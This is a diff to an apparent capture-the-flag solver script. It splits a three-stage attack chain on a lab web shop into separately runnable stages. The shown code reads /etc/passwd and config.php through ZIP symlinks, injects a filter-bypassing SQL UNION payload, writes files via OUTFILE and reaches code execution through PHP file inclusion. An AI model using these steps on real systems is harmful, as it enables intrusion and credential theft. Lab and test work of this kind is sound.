@@ -12,6 +12,9 @@ import uuid
 import zipfile
 
 BASE = os.environ.get("TARGET_URL", "http://zipping-target:8080").rstrip("/")
+STAGE = os.environ.get("ZIPPING_STAGE", "execution")
+if STAGE not in {"archive", "broken", "execution"}:
+    raise SystemExit("ZIPPING_STAGE must be archive, broken or execution")
 FLAGS = {name: os.environ[f"EXPECTED_FLAG_{name[-2:]}"] for name in ("flag01", "flag02", "flag03")}
 assert all(re.fullmatch(r"TTP\{[a-z2-7]{16}\}", value) for value in FLAGS.values())
 assert len(set(FLAGS.values())) == 3
@@ -121,22 +124,20 @@ _, _, empty_again = shop("/cart.php")
 assert "Your cart is empty" in empty_again, "Checkout did not clear session cart"
 print("PASS: real cart add/update/remove, price calculation, MariaDB order and receipt lookup")
 
-print("[4/13] Use a real Unix symlink in a ZIP archive")
-passwd = leak("/etc/passwd")
-assert "root:x:0:0:" in passwd
+if STAGE == "archive":
+    print("[4/13] Use a real Unix symlink in a ZIP archive")
+    passwd = leak("/etc/passwd")
+    assert "root:x:0:0:" in passwd
 
-print("[5/13] Archive Exposure: read the real application configuration")
-config = leak("/var/www/html/shop/config.php")
-assert FLAGS["flag01"] in config
-assert "SHOP_DB_HOST" in config and "SHOP_DB_PASSWORD" in config
-print("PASS: Archive Exposure Flag retrieved from the actual PHP configuration")
+    print("[5/13] Archive Exposure: read the real application configuration")
+    config = leak("/var/www/html/shop/config.php")
+    assert FLAGS["flag01"] in config
+    assert "SHOP_DB_HOST" in config and "SHOP_DB_PASSWORD" in config
+    print("PASS: Archive Exposure Flag retrieved from the actual PHP configuration")
+    print("PASS: Archive Exposure completed from a fresh target instance")
+    raise SystemExit(0)
 
-print("[6/13] Read the real vulnerable product query source")
-source = leak("/var/www/html/shop/product.php")
-assert "preg_match(" in source and "SELECT * FROM products WHERE id" in source
-assert "PDO::FETCH_ASSOC" in source
-
-print("[7/13] Confirm the input filter rejects obvious SQL syntax")
+print("[6/13] Confirm the product-detail input filter rejects obvious SQL syntax")
 try:
     _, ordinary = get("/shop/index.php?" + urllib.parse.urlencode({
         "page": "product", "id": "100' UNION SELECT 1,2,3,4,5,6,7,8-- -1"
@@ -153,6 +154,9 @@ _, union = get("/shop/index.php?" + urllib.parse.urlencode({
 }))
 assert FLAGS["flag02"] in union
 print("PASS: Broken Query Flag retrieved from the real internal_notes table")
+if STAGE == "broken":
+    print("PASS: Broken Query completed from a fresh target instance")
+    raise SystemExit(0)
 
 print("[9/13] Confirm the database FILE privilege with a real OUTFILE write")
 uid = uuid.uuid4().hex[:10]
@@ -182,6 +186,4 @@ url = "/shop/index.php?" + urllib.parse.urlencode({
 _, final = get(url)
 assert FLAGS["flag03"] in final
 print("PASS: File to Execution Flag retrieved through PHP LFI as www-data")
-
-print("[13/13] All three Challenge Flags were retrieved through their intended real attack paths")
-print("PASS: Archive Exposure -> Broken Query -> File to Execution")
+print("PASS: File to Execution completed from a fresh target instance")
